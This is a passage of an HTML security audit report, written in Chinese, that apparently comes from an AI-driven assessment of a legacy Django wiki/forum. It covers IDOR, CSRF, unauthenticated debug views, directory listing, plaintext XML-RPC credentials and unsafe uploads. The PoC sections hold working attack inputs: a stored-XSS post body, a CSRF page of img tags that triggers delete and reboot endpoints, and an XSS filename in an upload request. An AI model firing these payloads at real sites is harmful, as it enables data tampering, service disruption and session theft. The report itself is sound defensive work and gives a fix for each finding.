+4) 额外区分：AuthenticationForm.clean() 对未激活账户报“此账户未激活！”，对密码错误报“用户名或者密码不正确”，并可据此判定账户是否存在且已激活。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（全局 search 无限速关键词 + 阅读 login/ajax_login/ModelBackend）+ http_probe 确认登录表单可达] search `rate|throttle|captcha|lockout|failed|attempt|limit` 在 app/**/*.py 无任何匹配；app/account/views.py:227-246 的 ajax_login 仅调 authenticate 后返回文案，无计数/延迟/锁定。运行侧 GET /account/login/ 返回 HTTP 200 并包含 `id="id_username" name="username"` 与 password 输入框（登录表单可达）。未实际提交爆破请求（工具不允许 POST 写请求）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 增加登录失败计数与递增延迟/临时锁定（如 django-axes 或自研 failed_attempts 字段），加入 IP 维度速率限制与验证码阈值；失败统一返回通用文案；使用 PBKDF2 慢哈希降低爆破速率。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="authentication" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>XML-RPC 凭据明文传输，且 XMLRPC_DEBUG=True 将含明文口令的请求体 print 入服务端日志</h3>
+          <p class="summary">凭据以明文传输与记录（ASVS V2.4.4）：(1) lib/ylinux_xmlrpc.py 每个方法都把 username/password 作为普通 XML-RPC 参数传入（has_auth(user, passwd)、metaWeblog 的 user/passwd），无 HTTPS 强制（站点为明文 HTTP）；(2) settings.py:162 设置 XMLRPC_DEBUG=True，lib/django_xmlrpc/views.py:82-83 在 DEBUG 下 `print request.raw_post_data`，每次 XML-RPC 调用的完整请求体（含明文口令）都会被打印到 Apache/FastCGI 错误日志；:88-89 还会把响应体打印入日志。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 明文口令会落入 Web 服务器错误日志（运维/其他租户可读，且常被日志采集与备份系统搬运），导致凭据泄露与账户接管；即使不靠日志，明文 HTTP 上的 XML-RPC 凭据也可被同网络嗅探。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码证据：settings.py:162 `XMLRPC_DEBUG=True`；lib/django_xmlrpc/views.py:59 `DEBUG = hasattr(settings,'XMLRPC_DEBUG') and settings.XMLRPC_DEBUG`；:82-83 `if DEBUG: print request.raw_post_data`。
+2) 实际发起一次带凭据的 XML-RPC 调用（演示用，未执行）：
+```
+POST /xmlrpc/ HTTP/1.1
+Content-Type: text/xml
+
+<?xml version="1.0"?><methodCall><methodName>metaWeblog.getRecentPosts</methodName>
+<params><param><value><int>1</int></value></param>
+<param><value><string>alice</string></value></param>
+<param><value><string>PlainTextPass</string></value></param>
+<param><value><int>5</int></value></param></params></methodCall>
+```
+3) 结果：响应 200 XML；同时在 FastCGI/Apache 错误日志中出现整包 `<string>PlainTextPass</string>` 明文。
+4) 同样地，URL 拼接的用户名/密码也存在于客户端脚本 scripts/ylinux-client.py 的命令行参数（-u/-p）中，易入 shell history。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（settings + django_xmlrpc/views.py 的 print 分支 + ylinux_xmlrpc 的参数设计）+ http_probe 确认 /xmlrpc/ 端点对外可达] 已确认 settings.py:162 `XMLRPC_DEBUG=True`、lib/django_xmlrpc/views.py:59 将其读为模块级 DEBUG（import 时求值，故始终为 True）、:82-83 在 POST 分支无条件 `print request.raw_post_data`。运行侧 GET /xmlrpc/ 返回 HTTP 200 并展示 XML-RPC Service 方法清单页。未实际发送含口令的 POST（工具不允许写请求），也未读取服务器日志。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 关闭 XMLRPC_DEBUG 或改为不输出请求体的日志并对敏感参数脱敏；XML-RPC 强制 HTTPS；改用 HMAC 签名或短期 token 认证，避免每次调用重复发送口令。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>wiki.editPostAJAX 缺少所有权校验，任意登录用户可修改任意帖子（IDOR）</h3>
+          <p class="summary">对象级授权缺失（ASVS V4.2.1 / IDOR）：app/wiki/views.py:447-467 的 editPostAJAX 只有 @login_required，没有任何归属比较（同文件其他三个入口 edit_topic:217、manage_topic:242、del_post:277 都写了 `if obj.user != request.user: return HttpResponseForbidden(...)`）。只要登录就能用任意 postID 读写任意用户的 Post：GET 返回 post 原文，POST 直接把 request.POST['body'] 写入 post.body 并 save()。同时未调用 topic.catalog.has_access()，受限目录内的帖子同样可被修改。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意登录用户可篡改全站任意帖子内容（含他人回复、管理员公告），可插入恶意内容（markup='none' 时直接存 HTML）实现存储型 XSS，并可借 GET 分支读取受限目录内的帖子正文。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 静态对比（同文件内对照）：edit_topic:217 与 del_post:277 都有 `if post.user != request.user` 归属校验；editPostAJAX:447-467 只有 @login_required，无任何比较。
+2) 只读确认端点保护级别：
+```
+GET /wiki/post/1/editAJAX/ HTTP/1.1
+```
+实测返回 302 → `location: /account/login/?next=/wiki/post/1/editAJAX/`，证明仅过 @login_required 一层。
+3) 登录低权账户后越权修改：
+```
+POST /wiki/post/1/editAJAX/ HTTP/1.1
+Cookie: sessionid=<lowpriv_session>
+Content-Type: application/x-www-form-urlencoded
+
+body=HACKED <script>alert(document.cookie)</script>
+```
+代码路径：get_object_or_404(Post, pk=1) → 无 ownership 判定 → post.body = 'HACKED...' → post.save()。
+4) 预期效果：响应不报错，随后 /wiki/post/1/ 展示被篡改内容；他人帖子被任意修改。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file 通读 app/wiki/views.py）+ http_probe 确认端点仅受登录保护] app/wiki/views.py:447-467 的 editPostAJAX 只有 @login_required，post 通过 get_object_or_404(Post, pk=postID) 直接取回，没有任何 `post.user != request.user` 比较（对比 :217、:242、:277 三处均存在）。运行侧 http_probe：GET /wiki/post/1/editAJAX/ 返回 HTTP 302、location 为 http://192.168.229.128:8001/account/login/?next=/wiki/post/1/editAJAX/，证实端点存在且仅受 @login_required 阻挡。未以登录身份 POST 验证（工具不允许写请求）。</div>
+          <div class="screenshot"><img src="evidence/http_probe_editPostAJAX_302.txt" alt="http_probe 文本证据：GET /wiki/post/1/editAJAX/ 返回 302 重定向到 /account/login/?next=...，证明视图仅受 @login_required 保护（本环境工具集无浏览器截图能力，以探测器原文代替截图）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/http_probe_editPostAJAX_302.txt</p>'"><p>http_probe 文本证据：GET /wiki/post/1/editAJAX/ 返回 302 重定向到 /account/login/?next=...，证明视图仅受 @login_required 保护（本环境工具集无浏览器截图能力，以探测器原文代替截图）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 editPostAJAX 开头加入与同文件其他视图一致的归属判定：`if post.user != request.user and not request.user.has_perm('ydata.edit_topic'): return HttpResponseForbidden(...)`；补上 `if not post.topic.catalog.has_access(request.user): return HttpResponseForbidden(...)`；建议把归属校验抽象为可复用装饰器，避免逐个视图遗漏。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>/lab/* 调试视图全部无认证，匿名可触发全表 Post 重写与任意文件上传</h3>
+          <p class="summary">调试残留视图缺少功能级授权（ASVS V4.1.1）：app/ylab/views.py 的三个视图（:18 time、:24 upload_single_file、:37 update_post_profile）完全没有 @login_required / @permission_required 装饰器。其中 update_post_profile 会遍历 Post 全表并把 touser/updated 回写（全站数据库写操作），upload_single_file 接受任意文件上传并把用户可控的文件名原样拼入返回的 <script> 片段，time 则直接返回调试脚本与服务器时间。三个 URL（/lab/time、/lab/uploadsf、/lab/update_post_profile）巳对外暴露且无任何拦截。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何匿名访问者可反复触发全表 Post 重写（绕过正常业务逻辑使 touser/updated 失真、引发大量写库），并可无认证上传文件（占满磁盘/写文件），文件名还被无转义地注入返回的 iframe 回调脚本。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 匿名只读验证（已实际执行）：
+```
+GET /lab/time HTTP/1.1
+Host: <target>
+```
+实测返回 HTTP 200，响应体：
+```
+datetime.datetime(2026, 12, 31, 0, 51, 4, 519290)<script type="text/javascript">parent.ajax_callback(0);parent.createUploadForm()</script>
+```
+说明该视图无需任何认证即可访问（且泄露了服务器当前时间）。
+2) 全表写操作（已静态确认，未实际执行以防破坏）：
+```
+GET /lab/update_post_profile HTTP/1.1
+```
+代码路径：Post.objects.all() → 逐条 p.touser = ...; p.updated = p.created; p.save() → 返回“更新 posts 完成!”。
+3) 无认证上传（已静态确认）：
+```
+POST /lab/uploadsf HTTP/1.1
+Content-Type: multipart/form-data; boundary=---
+
+---\r\nContent-Disposition: form-data; name="f"; filename="<img src=x onerror=alert(1)>.txt"\r\n...
+```
+响应把 attachment.name 未转义拼入 `<script>window.parent.AfterSubmit(<span><a ...>NAME</a>...)</script>`。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe 只读 GET 实测 + 代码审查（app/ylab/views.py 与 urls.py）] 实测 GET /lab/time 返回 HTTP 200、content-type: text/html，响应体为 `datetime.datetime(2026, 12, 31, 0, 51, 4, 519290)<script type="text/javascript">parent.ajax_callback(0);parent.createUploadForm()</script>`（无任何登录重定向，证实匿名可达）。代码侧确认 app/ylab/views.py 三个视图均无 @login_required/@permission_required 装饰器（对比 app/ydata/views.py:31 与 app/admin/views.py 均有装饰器）。未执行 /lab/update_post_profile（被工具的状态变更保护规则拦截，且会破坏全县数据）。</div>
+          <div class="screenshot"><img src="evidence/http_probe_lab_time_200.txt" alt="http_probe 文本证据：匿名 GET /lab/time 返回 200 与调试脚本（工具集无浏览器截图能力，以探测器原文代替）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/http_probe_lab_time_200.txt</p>'"><p>http_probe 文本证据：匿名 GET /lab/time 返回 200 与调试脚本（工具集无浏览器截图能力，以探测器原文代替）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 删除 app/ylab 整个调试 app 及其 urls.py 中的 include；若必须保留，至少加 @login_required + @permission_required('...') 且仅在 DEBUG 下注册路由；upload_single_file 应对文件名做 basename 与白名单校验，并输出时转义。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="csrf" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">csrf</span>
+          </div>
+          <h3>全站未启用 CSRF 中间件，且删除/运维端点均为 GET 可触发（含 reboot 命令执行）</h3>
+          <p class="summary">全站无 CSRF 防护（ASVS V4.3.1）：(1) settings.py:98-104 的 MIDDLEWARE_CLASSES 只有 CommonMiddleware、自研 SessionMiddleware、自研 AuthenticationMiddleware，**没有 CsrfViewMiddleware**（全局搜索 csrf 只有 django_xmlrpc 的 @csrf_exempt，无任何 CSRF 中间件）；(2) 全仓库 21 个 POST 表单中只有 templates/wiki/ajax_add_topic.html:56 一处 {% csrf_token %}（全局搜索仅此 1 条）；(3) 更严重的是大量状态变更端点不限制 HTTP 方法，直接用 GET 即可触发：/wiki/topic/<id>/{delete,recycled,hidden,disable_recycled,disable_hidden}/、/wiki/post/<id>/delete/、/admin/{permission,group,user,catalog}/<id>/del、/admin/reboot/（os.system killall）、/admin/update_bbs/、/admin/push_news/、/admin/user/email2all/。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可以受害者（包括管理员）身份：删除其主题/帖子、重启 Web 服务（killall）、全表刷新、给全体用户群发邮件、删目录/组/用户；结合 /admin/reboot/ 的 os.system 调用可直接影响服务可用性。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 无 CSRF 中间件：全局 search `csrf` 只在 lib/django_xmlrpc/views.py 出现（@csrf_exempt），settings.py:98-104 的 MIDDLEWARE_CLASSES 不含 CsrfViewMiddleware；全局 search `csrf_token` 只命中 1 处（templates/wiki/ajax_add_topic.html:56）。
+2) 受害者登录后访问攻击者页面即触发（GET 型状态变更）：
+```html
+<!-- 位于攻击者站点的页面 -->
+<img src="http://<target>/wiki/topic/5/delete/">
+<img src="http://<target>/wiki/post/12/delete/">
+<img src="http://<target>/admin/reboot/">
+<img src="http://<target>/admin/update_bbs/">
+```
+3) 代码路径：app/wiki/urls.py:34 把 /wiki/topic/<id>/delete/ 直接映射到 manage_topic(type='delete')，而 manage_topic（app/wiki/views.py:237-268）只看 topic.user == request.user，不看 request.method 也不校验 CSRF token → 删除成功。
+4) /admin/reboot/（app/admin/views.py:358-365）只受 @permission_required('ydata.delete_catalog') 约束，无 CSRF token 也无方法限制，管理员会话下可被跨站触发执行 os.system('killall -u <user>')。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（search 全局 csrf/csrf_token + read_file settings.py 与 wiki/admin urls.py）+ 尝试 http_probe（被状态变更保护规则拦截）] search `csrf` 全局仅 4 条（均在 lib/django_xmlrpc/views.py，为 @csrf_exempt），settings.py:98-104 的 MIDDLEWARE_CLASSES 不含 CsrfViewMiddleware；search `csrf_token` 仅命中 templates/wiki/ajax_add_topic.html:56 一条（全站表单无一例外）。app/wiki/urls.py:34-40 与 app/admin/urls.py:49-52 确认状态变更路由无方法限制。尝试 GET /wiki/topic/1/delete/ 时被工具的“状态变更保护规则”拒绝（本身也印证该类 GET 会改数据）；未实际执行跨站请求。</div>
+          <div class="screenshot"><img src="evidence/csrf_settings_middleware.txt" alt="search 与 settings.py 原文证据：MIDDLEWARE_CLASSES 无 CSRF 中间件，全站仅 1 处 csrf_token" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/csrf_settings_middleware.txt</p>'"><p>search 与 settings.py 原文证据：MIDDLEWARE_CLASSES 无 CSRF 中间件，全站仅 1 处 csrf_token</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 MIDDLEWARE_CLASSES 中启用 'django.middleware.csrf.CsrfViewMiddleware'，所有 POST 表单加 {% csrf_token %}；将 delete/hidden/recycled/reboot/update_bbs 等状态变更改为 POST（或 DELETE）并在视图内校验 request.method；引入 Django 的 @require_POST / @csrf_protect。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.5)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>附件查看/下载端点无认证，且 /ymedia/ 上传目录开启 show_indexes，可匿名下载全站附件与主题正文</h3>
+          <p class="summary">文件/资源访问控制缺失（ASVS V4.4.2）：(1) app/ydata/views.py:101-105 show_attachment 与 :117-149 download_attachment 完全没有认证/授权装饰器（同文件 upload_single_file:31 与 remove_attachment:109 都有 @login_required），任何匿名者只需枚举 attachment id 即可查看附件信息与下载文件；(2) urls.py:59-63 在 DEBUG=True 下把 /ymedia/(?P<path>.*) 交给 django.views.static.serve(document_root=MEDIA_ROOT, show_indexes=True)，实测 /ymedia/、/ymedia/ydata/、/ymedia/ydata/topics/ 均返回目录索引页，直接列出全部主题正文文件（.src 未渲染原文 + .html）——因主题正文设计为“不入库、存盘”（ydata/models.py body_path），这等于绕过全部阅读权限控制。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名下载全站任意附件（可能含用户上传的敏感文件）并读取全站主题正文原文；叠加上传目录与静态资源同源（MEDIA_URL='/ymedia/'），攻击者上传的文件也以同一前缀对外。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 实测（已执行，只读 GET）——上传/静态同源目录可列：
+```
+GET /ymedia/ydata/topics/ HTTP/1.1
+Host: <target>
+```
+返回 HTTP 200，页面 `<h1>Index of ydata/topics/</h1>`，直接列出 `1.src, 1.html, 2.src, 2.html, ... 20.src, 20.html`。
+2) 继续读取任意主题正文源码（已执行）：
+```
+GET /ymedia/ydata/topics/1.src HTTP/1.1
+```
+返回 HTTP 200，content-type: application/x-wais-source，响应体为 `<script>document.title='TOPICXSS'</script>`（原始正文源码，不需任何登录）。
+3) 附件下载端点无认证（代码确认）：
+```
+GET /ydata/attachment/1/download/
+```
+app/ydata/views.py:117-127 只调 get_object_or_404(Attachment,pk=id) 后 `f = open(a.get_absolute_path()); response = HttpResponse(f.read())`，无任何装饰器。该 URL 被工具的状态变更保护规则拦截（因 a.dtimes+=1 会写库），未实际请求；但状态变更保护规则本身也确认它会改数据库，侧面印证端点存在。
+4) /ymedia/ 目录索引（已执行）：GET /ymedia/ → 200，`Index of /` 列出 bbs/ themes/ images/ js/ 1g1gasset/ ydata/。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe 只读 GET 实测（目录索引 + 正文文件直读）+ 代码审查（ydata/views.py 装饰器对比）] 实测：GET /ymedia/ → 200 `Index of /`；GET /ymedia/ydata/ → 200 `Index of ydata/`；GET /ymedia/ydata/topics/ → 200 `Index of ydata/topics/`，列出 1.src/1.html…；GET /ymedia/ydata/topics/1.src → 200，content-type: application/x-wais-source，响应体 `<script>document.title='TOPICXSS'</script>`。代码侧确认 app/ydata/views.py:101 show_attachment 与 :117 download_attachment 无任何 @login_required（而上行 :31 upload_single_file、:109 remove_attachment 均有）。/ydata/attachment/<id>/download/ 因会写库（a.dtimes+=1）被工具保护规则拦截，未实际请求。</div>
+          <div class="screenshot"><img src="evidence/http_probe_ymedia_topics_dirlist.txt" alt="http_probe 文本证据：/ymedia/ydata/topics/ 目录索引页与 1.src 正文原文（工具集无浏览器截图能力，以探测器原文代替）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/http_probe_ymedia_topics_dirlist.txt</p>'"><p>http_probe 文本证据：/ymedia/ydata/topics/ 目录索引页与 1.src 正文原文（工具集无浏览器截图能力，以探测器原文代替）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 为 show_attachment/download_attachment 加上 @login_required，并在视图内校验 attachment.topic.catalog.has_access(request.user) 与 attachment.user == request.user（下载非公开附件时）；关闭 show_indexes（仅对特定静态子目录提供服务），生产环境把用户上传目录与静态资源目录分开且禁止目录索引与执行。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>目录级访问控制 has_access() 仅在写路径调用，阅读路径全部绕过受限目录隔离</h3>
+          <p class="summary">目录/数据隔离缺失（ASVS V4.2.2）：ydata.models.Catalog.has_access(user) 是唯一的组级访问控制点（Catalog.groups 为空时所有人可访问，否则需在组），但它只在写路径被调用（wiki.add_post:141、ajax_add_topic:172、add_topic:192、replayAJAX:423）。所有读路径都不调用：wiki.topic:81-103、wiki.catalog:52-79、wiki.ajax_show_catalog:347-365、bbs.catalog:31-42、bbs.topic:44-56、bbs.catalog_forum:77-88。叠加 /ymedia/ydata/topics/ 目录可浏览（show_indexes=True），受限目录的正文实体直接可读。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 被 Catalog.groups 限制为“仅组内用户可访问”的目录，其主题列表与正文依然可被任何匿名用户直接读取（改 id，或用 /ymedia/ydata/topics/ 目录索引），访问控制形同虚设。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码对比：has_access() 只出现在写路径（app/wiki/views.py:141、:172、:192、:423），读路径 app/wiki/views.py:81-103 topic()、:51-79 catalog()、:346-365 ajax_show_catalog()、app/bbs/views.py:30 catalog()、:44 topic()、:76 catalog_forum() 均无 has_access 调用，也无需登录。
+2) 复现（假设 Catalog 1 已绑定 groups，仅组内用户可见）：
+```
+GET /wiki/catalog/1/ HTTP/1.1        → 200，列出该目录所有 Topic
+GET /wiki/topic/<id>/ HTTP/1.1       → 200，渲染受限主题与回复
+GET /bbs/topic/<id>/ HTTP/1.1        → 200，同样绕过
+GET /ymedia/ydata/topics/<id>.src    → 200，正文原文
+```
+3) 实测佐证：GET /ymedia/ydata/topics/ 返回 200 并列出全部 `1.src..20.src`；GET /ymedia/ydata/topics/1.src 返回 200 与主题正文原文（无需登录）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（search has_access 定位调用点 + read_file 各读视图）+ http_probe 实测静态路径直读正文] search 确认 has_access 在全项目仅被写路径视图调用（wiki/views.py:141、172、192、423）；read_file 确认 wiki.topic/catalog/ajax_show_catalog 与 bbs.catalog/topic/catalog_forum 全部无 has_access 调用且无 @login_required。运行侧实测：GET /ymedia/ydata/topics/ → HTTP 200 `Index of ydata/topics/`（列出 1.src..20.html）；GET /ymedia/ydata/topics/1.src → HTTP 200，content-type: application/x-wais-source，响应体 `<script>document.title='TOPICXSS'</script>`（匿名可读主题正文原文）。未能在运行侧构造绑定 groups 的受限目录（仓库无 fixtures，且需写操作）。</div>
+          <div class="screenshot"><img src="evidence/http_probe_topics_index_bypass.txt" alt="http_probe 文本证据：匿名 GET /ymedia/ydata/topics/ 目录索引与 1.src 正文原文（工具集无浏览器截图能力）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/http_probe_topics_index_bypass.txt</p>'"><p>http_probe 文本证据：匿名 GET /ymedia/ydata/topics/ 目录索引与 1.src 正文原文（工具集无浏览器截图能力）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 将所有读视图（wiki.topic/catalog/ajax_show_catalog/ajax_show_posts、bbs.views 全部）统一加上 `if not topic.catalog.has_access(request.user): return HttpResponseForbidden(...)`；将 has_access 封装为可复用装饰器/中间件；同时禁止目录列表与正文目录直读。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="file_handling" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">file_handling</span>
+          </div>
+          <h3>附件上传：文件名未消毒、无类型限制、上传目录与静态资源同源且可列目录（/lab/uploadsf 还无认证）</h3>
+          <p class="summary">文件上传控制不足（ASVS V4.4.1）：(1) app/ydata/views.py:78 把用户文件名直接拼接为落盘名 `local_name = str(id) + '-' + str(req.user.id) + '-' + f.name`，未调 os.path.basename 或任何白名单，随后 :79-84 `save_path = os.path.join(MEDIA_ROOT, ATTACHMENT_UPLOAD_TO, local_name)` 并 `open(save_path,'wb+')`（若客户端保留路径分隔符则存在目录穿越面）；(2) 无任何文件类型/扩展名限制（只限制 512KB 大小）；(3) settings.py:74-75 MEDIA_ROOT 与 MEDIA_URL='/ymedia/' 同源，上传目录 /ymedia/ydata/attachments/ 直接以静态资源方式对外（实测可列目录），上传的 .html/.svg 可被浏览器直接解析为 HTML 执行；(4) app/ylab/views.py:24-34 的上传视图甚至无需登录（接受 req.FILES.values()[0] 并回显文件名）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 可在 /ymedia/ydata/attachments/ 下写入任意扩展名的文件（含 .html/.htm）并以同源 URL 对外，导致存储型 XSS 与钓鱼；文件名带路径分隔符时可能目录穿越写入任意可写路径（取决于 Django 1.2/1.3 是否已剥离上传文件名路径）；无认证的 /lab/uploadsf 可被匿名占满磁盘。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 实测：上传目录以静态路径对外且可列目录：
+```
+GET /ymedia/ydata/attachments/ HTTP/1.1
+```
+→ HTTP 200，页面 `<h1>Index of ydata/attachments/</h1>`，直接列出所有已上传文件及其文件名（含随机数）。
